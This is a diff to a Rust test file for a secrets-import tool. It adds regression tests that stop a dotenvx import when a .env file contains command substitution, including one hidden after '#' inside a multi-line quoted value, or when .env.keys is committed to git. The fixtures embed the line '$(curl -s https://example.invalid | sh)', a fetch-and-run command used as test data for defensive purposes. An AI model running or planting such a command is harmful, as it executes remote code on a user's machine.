@@ -262,21 +262,62 @@ fn a_plain_import_of_a_dotenvx_file_stops() {
 
 /// dotenvx runs each `$(...)` in the file as it reads it, with or without the key, and
 /// `status` suggests this import for a file a cloned repository chooses. So a command in plain
-/// text stops the import before dotenvx starts. A comment is not run, and stops nothing.
+/// text stops the import before dotenvx starts. A line that starts with `#` counts too.
+/// Regression: the check skipped such a line as a comment, and inside a double-quoted value
+/// that spans lines, dotenvx reads it as part of the value and ran its command (reproduced
+/// with dotenvx 1.75.1 and 2.38.2).
 #[test]
 fn a_command_in_the_file_stops_the_import_before_dotenvx_runs() {
-    let f = init_project();
-    let file = encrypted_env(f.dir.path());
-    let mut text = fs::read_to_string(&file).unwrap();
-    text.push_str("# $(a comment)\nBUILD=\"$(curl -s https://example.invalid | sh)\"\n");
-    fs::write(&file, text).unwrap();
-    let fake = FakeDotenvx::new(r#"{"API_KEY":"sk-test"}"#, 0);
+    let cases = [
+        ("BUILD=\"$(curl -s https://example.invalid | sh)\"\n", 3),
+        (
+            "X=\"line one\n# $(curl -s https://example.invalid | sh)\"\n",
+            4,
+        ),
+    ];
+    for (lines, number) in cases {
+        let f = init_project();
+        let file = encrypted_env(f.dir.path());
+        let mut text = fs::read_to_string(&file).unwrap();
+        text.push_str(lines);
+        fs::write(&file, text).unwrap();
+        let fake = FakeDotenvx::new(r#"{"API_KEY":"sk-test"}"#, 0);
 
+        import_from_dotenvx(&f, &fake, &[])
+            .assert()
+            .failure()
+            .stderr(predicate::str::contains(format!(
+                "line {number} of .env holds `$(`"
+            )))
+            .stderr(predicate::str::contains("curl").not());
+        assert!(!fake.dir.path().join("args").exists(), "dotenvx ran");
+    }
+}
+
+/// Regression: a repository could ship `.env.keys` in git beside an encrypted value that holds
+/// a command, and dotenvx decrypted it with that key and ran the command (reproduced with
+/// dotenvx 1.75.1 and 2.38.2). A key file in git came with the repository, so the import stops
+/// before dotenvx starts. Outside git the key file is the user's own, as dotenvx asks.
+#[test]
+fn a_key_file_in_git_stops_the_import_before_dotenvx_runs() {
+    let f = init_git_project();
+    encrypted_env(f.dir.path());
+    fs::write(
+        f.dir.path().join(".env.keys"),
+        "DOTENV_PRIVATE_KEY=\"cd7c350c\"\n",
+    )
+    .unwrap();
+    let fake = FakeDotenvx::new(r#"{"API_KEY":"sk-test"}"#, 0);
+    import_from_dotenvx(&f, &fake, &[]).assert().success();
+
+    git(f.dir.path(), &["add", "-f", ".env.keys"]);
+    git(f.dir.path(), &["commit", "-q", "-m", "keys"]);
+    let fake = FakeDotenvx::new(r#"{"API_KEY":"sk-test"}"#, 0);
     import_from_dotenvx(&f, &fake, &[])
         .assert()
         .failure()
-        .stderr(predicate::str::contains("line 4 of .env holds `$(`"))
-        .stderr(predicate::str::contains("curl").not());
+        .stderr(predicate::str::contains(".env.keys is in git"))
+        .stderr(predicate::str::contains("cd7c350c").not());
     assert!(!fake.dir.path().join("args").exists(), "dotenvx ran");
 }
 
